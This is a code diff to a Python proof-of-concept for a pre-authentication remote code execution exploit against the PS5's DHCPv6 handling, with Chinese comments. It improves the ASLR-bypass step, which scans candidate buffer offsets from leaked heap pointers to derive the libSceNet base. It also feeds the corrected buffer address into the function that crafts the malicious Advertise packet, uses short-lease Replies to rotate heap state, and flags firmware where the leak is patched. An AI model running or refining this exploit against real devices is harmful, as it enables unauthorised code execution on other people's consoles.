@@ -31,6 +31,7 @@ import sys
 import time
 
 from offsets import SCENET as FIRMWARE_OFFSETS
+from offsets import LEAK_PATCHED
 import netenv
 from netenv import (
     IS_WINDOWS, IS_MACOS, IS_LINUX,
@@ -124,36 +125,55 @@ def derive_N(addr, pref, valid, fw):
 
     vprint(f'  [LEAK] fd = 0x{fd:016x}  bk = 0x{bk:016x}')
 
-    # bk 指向本次开机实际生效的接收槽位头：通常 N+buf_hdr；部分启动状态下
-    # 池基址整体偏移 0x118（实测），上游另见热/备槽位变体。故依次尝试
-    # 名义偏移、其向下对齐（本地实测方案）、bk 直接向下对齐（上游方案），
-    # 每个候选均以上游同款标准校验（对齐 + n_range + 池内偏移）。
+    # bk 指向本次开机实际生效的接收槽位头：通常 N+buf_hdr，但池分配器会因
+    # 主机硬件 / 启动状态 / 网络活动把接收缓冲挪到别的池内偏移（上游实测 12.20
+    # 会落在 buf_hdr+0x828；14.40 也可能与 14.00 不同）。N 必须是 n_align 对齐
+    # 且落在 n_range，同时 fd 也须落在池内，因此扫描所有满足这些条件的对齐
+    # buf_hdr 偏移，优先取 >= 标准 buf_hdr 且最接近的候选（缓冲区只会向后移动）。
     n_lo, n_hi = fw['n_range']
     align = fw['n_align']
-    nominal = bk - fw['buf_hdr']
-    candidates = [nominal, nominal & ~(align - 1), bk & ~(align - 1)]
-    N = None
-    for cand in candidates:
-        fd_off = fd - cand
-        if (cand % align == 0 and n_lo <= cand <= n_hi
-                and fw['pool_start'] <= fd_off <= fw['pool_end']):
-            N = cand
-            break
-    if N is None:
-        vprint(f'  [LEAK] 拒绝：bk=0x{bk:x} fd=0x{fd:x}（候选槽位 '
-               f'{", ".join(hex(c) for c in candidates)} 均未通过校验）')
-        return None
+    ps, pe = fw['pool_start'], fw['pool_end']
+    std_hdr = fw['buf_hdr']
 
-    fd_off = fd - N
-    vprint(f'  [LEAK] VALID: N=0x{N:x}  fd_off=0x{fd_off:x}')
-    return N
+    remainder = bk % align
+    candidates = []
+    for buf_hdr in range(remainder, pe, align):
+        if buf_hdr < ps:
+            continue
+        N = bk - buf_hdr
+        if not (n_lo <= N <= n_hi):
+            continue
+        fd_off = fd - N
+        if ps <= fd_off <= pe:
+            before = buf_hdr < std_hdr
+            dist = abs(buf_hdr - std_hdr)
+            candidates.append((before, dist, N, fd_off, buf_hdr))
+
+    if not candidates:
+        vprint(f'  [LEAK] 拒绝：bk=0x{bk:x} fd=0x{fd:x}（无候选 buf_hdr 能产生合法 N）')
+        return None, 0
+
+    candidates.sort()
+    for i, (bf, d, n, fo, bh) in enumerate(candidates):
+        tag = '*' if i == 0 else ' '
+        vprint(f'  [LEAK] {tag} 候选：N=0x{n:x}  buf_hdr=0x{bh:x}'
+               f'  fd_off=0x{fo:x}  dist=0x{d:x}'
+               f'{"  (小于标准偏移)" if bf else ""}')
+    _, _, N, fd_off, buf_hdr = candidates[0]
+    if len(candidates) > 1:
+        print(f'  [LEAK] {len(candidates)} 个候选 — '
+              f'选用 buf_hdr=0x{buf_hdr:x}（dist=0x{candidates[0][1]:x}）')
+    vprint(f'  [LEAK] VALID: N=0x{N:x}  fd_off=0x{fd_off:x}'
+           f'  (buf_hdr=0x{buf_hdr:x})')
+    return N, buf_hdr
 
 
 # ─── 交互 2：代码执行 ───────────────────────────────────
 
-def craft_exploit(N, txid, cid, iaid, message, fw):
+def craft_exploit(N, actual_buf_hdr, txid, cid, iaid, message, fw):
     TMR6 = N + fw['timer_mgr']
-    BUF  = N + fw['buf_recv']
+    # 接收缓冲的数据区 = 池块头(buf_hdr 实际位置) + 0x18 池块头 + 0x10 缓冲头
+    BUF  = N + actual_buf_hdr + 0x28
     DISP = N + fw['dispatcher']
     FUNC = N + fw['sendnotif']
     STRUCT_PTR = BUF + DS_OFF
@@ -287,6 +307,11 @@ def main():
     print('  PS5 DHCPv6 预认证远程代码执行')
     print(f'  固件版本 {args.firmware} | {plat} | 无需越狱')
     print('=' * 64)
+    if args.firmware in LEAK_PATCHED and not args.leak_only:
+        print(f'[!] {args.firmware} 已修补 IA_NA 越界读取（交互 1 的 ASLR 泄漏拿不到 '
+              f'Request），完整利用链无法在此固件上完成。')
+        print(f'    该固件仅支持漏洞检测：poc.py --firmware {args.firmware} --leak-only -v')
+        print('=' * 64)
 
     vprint(f'  [NET] 固件版本偏移量：{", ".join(f"{k}=0x{v:x}" if isinstance(v, int) else f"{k}={v}" for k, v in fw.items())}')
 
@@ -368,7 +393,7 @@ def main():
             send_pkt(sock, cycle_pkt, rs, ifidx)
             continue
 
-        N = derive_N(addr, pref, valid, fw)
+        N, actual_buf_hdr = derive_N(addr, pref, valid, fw)
         if N is None:
             print(f'[!] 泄露数据被拒绝 —— 发送短 Reply 以轮换堆状态')
             vprint(f'  [HEAP] 回复 1 秒租约，释放/重新分配 PS5 缓冲区')
@@ -378,6 +403,8 @@ def main():
             continue
 
         print(f'[+] 绕过 ASLR：libSceNet 基址 = 0x{N:x}')
+        vprint(f'  [LEAK] 接收槽位 buf_hdr=N+0x{actual_buf_hdr:x}，'
+               f'数据区 BUF=N+0x{actual_buf_hdr + 0x28:x}')
         reply_pkt = craft_short_reply(rt, ro.get(OPT_CLIENTID, b''),
                  extract_iaid(ro.get(OPT_IA_NA, b'')), lifetime=2)
         vprint(f'  [SEND] 短 Reply（{len(reply_pkt)}B, lifetime=2s) to {rs}')
@@ -397,7 +424,7 @@ def main():
         return 1
 
     # ── 交互 2：代码执行 ─────────────────────────────────
-    print(f'\n[*] 准备利用载荷 (N=0x{N:x})...')
+    print(f'\n[*] 准备利用载荷 (N=0x{N:x}, buf=N+0x{actual_buf_hdr + 0x28:x})...')
 
     for attempt in range(8):
         if attempt == 2:
@@ -416,7 +443,7 @@ def main():
         iaid = extract_iaid(opts.get(OPT_IA_NA, b''))
         print(f'[+] 收到 Solicit，来自 {src}')
 
-        pkt = craft_exploit(N, txid, cid, iaid, args.message, fw)
+        pkt = craft_exploit(N, actual_buf_hdr, txid, cid, iaid, args.message, fw)
         vprint(f'  [SEND] 利用 Advertise（{len(pkt)}B) to {src}')
         vprint(f'  [SEND] 载荷目标：timer_mgr=N+0x{fw["timer_mgr"]:x}, '
                f'dispatcher=N+0x{fw["dispatcher"]:x}, '
